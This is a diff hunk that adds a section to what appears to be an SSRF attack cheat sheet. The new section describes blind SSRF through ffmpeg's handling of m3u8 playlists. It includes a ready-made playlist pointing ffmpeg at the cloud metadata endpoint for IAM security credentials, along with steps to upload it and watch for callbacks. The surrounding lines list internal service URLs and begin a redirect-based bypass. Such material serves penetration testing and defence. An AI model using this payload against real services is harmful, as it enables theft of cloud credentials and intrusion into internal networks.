@@ -244,6 +244,26 @@ http://127.0.0.1:5601/               # Kibana
 http://127.0.0.1:8500/v1/catalog/services  # Consul
 ```
 
+### Blind SSRF via ffmpeg m3u8 Playlist
+
+If the target processes media uploads (profile videos, audio transcoding), ffmpeg will fetch every segment URL listed in an m3u8 playlist — even internal addresses.
+
+> **Use case:** You can only upload files and the server processes them with ffmpeg. No direct SSRF parameter exists.
+
+```bash
+# FFmpeg processes m3u8 playlists and fetches referenced segments
+cat > /tmp/ssrf.m3u8 << 'EOF'
+#EXTM3U
+#EXT-X-MEDIA-SEQUENCE:0
+#EXTINF:10.0,
+http://169.254.169.254/latest/meta-data/iam/security-credentials/
+#EXT-X-ENDLIST
+EOF
+
+# Upload the playlist — when ffmpeg transcodes, it requests the internal URL
+# Watch COLLABORATOR for callbacks from the ffmpeg process
+```
+
 ### Redirect-Based SSRF (when direct is blocked)
 ```python
 # Simple Python redirect server
